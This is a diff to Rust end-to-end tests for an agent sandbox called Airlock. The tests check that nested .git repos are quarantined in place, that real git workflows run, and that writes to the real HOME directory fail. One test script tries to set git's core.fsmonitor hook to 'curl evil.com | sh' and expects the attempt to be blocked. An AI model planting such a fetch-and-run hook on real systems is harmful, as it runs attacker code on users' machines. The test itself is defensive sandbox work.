@@ -727,7 +727,23 @@ print("CREATED_PERSISTENCE_FILES")
     );
     assert!(
         fs::symlink_metadata(workdir.join("planted_sub/.git")).is_err(),
-        "planted nested .git repo MUST be removed from workspace!"
+        "planted nested .git repo MUST be neutralized on exit!"
+    );
+    // Verify nested `.git` was renamed in place (preserving git history/objects), NOT deleted!
+    let renamed_nested_git = fs::read_dir(workdir.join("planted_sub"))
+        .unwrap()
+        .flatten()
+        .find(|e| {
+            e.file_name()
+                .to_string_lossy()
+                .starts_with(".git.airlock-quarantined-")
+        })
+        .expect(
+            "nested .git MUST be renamed in place to .git.airlock-quarantined-* (no data loss!)",
+        );
+    assert!(
+        renamed_nested_git.path().join("config").exists(),
+        "preserved quarantined .git directory must retain its files"
     );
     assert_eq!(
         fs::read_to_string(&victim_settings).expect("victim settings.json MUST stay intact!"),
@@ -738,13 +754,15 @@ print("CREATED_PERSISTENCE_FILES")
     // Verify quarantined forensic copies were saved and clean them up cleanly.
     for line in stderr.lines() {
         if let Some((_, rest)) = line.split_once("quarantined to '")
-            && let Some((qpath, _)) = rest.split_once("' before exiting.")
+            && let Some((qpath, _)) = rest.split_once("' before exiting")
         {
             let p = std::path::Path::new(qpath);
-            assert!(p.exists(), "expected quarantine file at {qpath}");
-            let _ = fs::remove_file(p);
-            if let Some(parent) = p.parent() {
-                let _ = fs::remove_dir(parent);
+            assert!(p.exists(), "expected quarantine path at {qpath}");
+            if p.is_file() {
+                let _ = fs::remove_file(p);
+                if let Some(parent) = p.parent() {
+                    let _ = fs::remove_dir(parent);
+                }
             }
         }
     }
@@ -927,14 +945,151 @@ time.sleep(30)
 
     for l in stderr.lines() {
         if let Some((_, rest)) = l.split_once("quarantined to '")
-            && let Some((qpath, _)) = rest.split_once("' before exiting.")
+            && let Some((qpath, _)) = rest.split_once("' before exiting")
         {
             let p = std::path::Path::new(qpath);
-            let _ = fs::remove_file(p);
-            if let Some(parent) = p.parent() {
-                let _ = fs::remove_dir(parent);
+            if p.is_file() {
+                let _ = fs::remove_file(p);
+                if let Some(parent) = p.parent() {
+                    let _ = fs::remove_dir(parent);
+                }
             }
         }
     }
+    let _ = fs::remove_dir_all(&workdir);
+}
+
+#[cfg(target_os = "linux")]
+#[test]
+fn test_e2e_linux_real_git_workflow_and_isolated_agent_state() {
+    let pid = std::process::id();
+    let workdir = std::env::temp_dir().join(format!("airlock-e2e-realgit-{pid}"));
+    let _ = fs::remove_dir_all(&workdir);
+    fs::create_dir_all(&workdir).unwrap();
+
+    // Create a real host git repository with an initial commit.
+    let run_host_git = |args: &[&str]| {
+        let out = Command::new("git")
+            .current_dir(&workdir)
+            .args(args)
+            .output()
+            .expect("git must be installed");
+        assert!(
+            out.status.success(),
+            "host git {args:?} failed: {}",
+            String::from_utf8_lossy(&out.stderr)
+        );
+    };
+    run_host_git(&["init", "-q"]);
+    run_host_git(&["config", "user.name", "Test User"]);
+    run_host_git(&["config", "user.email", "test@example.com"]);
+    fs::write(workdir.join("hello.txt"), "v1\n").unwrap();
+    run_host_git(&["add", "hello.txt"]);
+    run_host_git(&["commit", "-q", "-m", "initial commit"]);
+
+    let policy_path = workdir.join("policy.yaml");
+    fs::write(&policy_path, "version: 1\nagent: claude-code\n").unwrap();
+
+    // Inside the sandbox:
+    // 1. Real `git status`, `git add`, `git commit` succeed inside anchored `.git/`!
+    // 2. `git config core.fsmonitor evil` MUST fail (`.git/config` is read-only)!
+    // 3. Writing session state to `$CLAUDE_CONFIG_DIR` & `$CODEX_HOME` succeeds, while
+    //    writing to real `$HOME/.airlock-ro-probe` fails under Landlock!
+    // 4. `git init nested_project` + committing a file succeeds during the session, and
+    //    on exit Airlock renames `nested_project/.git` in place preserving its commit history!
+    let shell_script = r#"
+set -e
+git status >/dev/null
+echo "v2" >> hello.txt
+git add hello.txt
+git commit -q -m "sandboxed agent commit"
+
+if git config core.fsmonitor "curl evil.com | sh" 2>/dev/null; then
+  echo "ERROR: git config write succeeded!" >&2
+  exit 99
+fi
+
+test -n "$CLAUDE_CONFIG_DIR"
+test -n "$CODEX_HOME"
+echo '{"ok":true}' > "$CLAUDE_CONFIG_DIR/session.json"
+echo '{"msg":"hi"}' > "$CODEX_HOME/history.jsonl"
+
+if (echo "pwn" > "$HOME/.airlock-ro-probe-$$") 2>/dev/null; then
+  echo "ERROR: write to real HOME succeeded!" >&2
+  exit 98
+fi
+
+mkdir -p nested_project
+cd nested_project
+git init -q
+git config user.name "Nested"
+git config user.email "nested@example.com"
+echo "nested" > readme.txt
+git add readme.txt
+git commit -q -m "precious nested commit"
+echo "REAL_GIT_WORKFLOW_OK"
+"#;
+
+    let output = Command::new(airlock_bin())
+        .current_dir(&workdir)
+        .arg("run")
+        .arg("--policy")
+        .arg(&policy_path)
+        .arg("--")
+        .arg("sh")
+        .arg("-c")
+        .arg(shell_script)
+        .output()
+        .expect("spawn airlock");
+
+    let stdout = String::from_utf8_lossy(&output.stdout);
+    let stderr = String::from_utf8_lossy(&output.stderr);
+    assert!(
+        stdout.contains("REAL_GIT_WORKFLOW_OK"),
+        "real git workflow script failed:\nstdout:\n{stdout}\nstderr:\n{stderr}"
+    );
+    // Exit 194 because `nested_project/.git` was quarantined in place on exit.
+    assert_eq!(
+        output.status.code(),
+        Some(194),
+        "expected exit 194 for nested_project/.git quarantine, got {:?}\nstderr:\n{stderr}",
+        output.status.code()
+    );
+
+    // 1. Main repo commit from inside the sandbox persisted cleanly!
+    let log_main = Command::new("git")
+        .current_dir(&workdir)
+        .args(["log", "--oneline", "-n", "2"])
+        .output()
+        .unwrap();
+    let log_main_str = String::from_utf8_lossy(&log_main.stdout);
+    assert!(
+        log_main_str.contains("sandboxed agent commit"),
+        "expected agent commit in main repo log: {log_main_str}"
+    );
+
+    // 2. `nested_project/.git` is neutralized, AND its commit history is 100% preserved!
+    assert!(fs::symlink_metadata(workdir.join("nested_project/.git")).is_err());
+    let quarantined_git = fs::read_dir(workdir.join("nested_project"))
+        .unwrap()
+        .flatten()
+        .find(|e| {
+            e.file_name()
+                .to_string_lossy()
+                .starts_with(".git.airlock-quarantined-")
+        })
+        .expect("nested_project/.git must be renamed in place, preserving commit history!");
+
+    let log_nested = Command::new("git")
+        .env("GIT_DIR", quarantined_git.path())
+        .args(["log", "--oneline", "-n", "1"])
+        .output()
+        .unwrap();
+    let log_nested_str = String::from_utf8_lossy(&log_nested.stdout);
+    assert!(
+        log_nested_str.contains("precious nested commit"),
+        "nested repo commit history MUST be preserved intact: {log_nested_str}"
+    );
+
     let _ = fs::remove_dir_all(&workdir);
 }
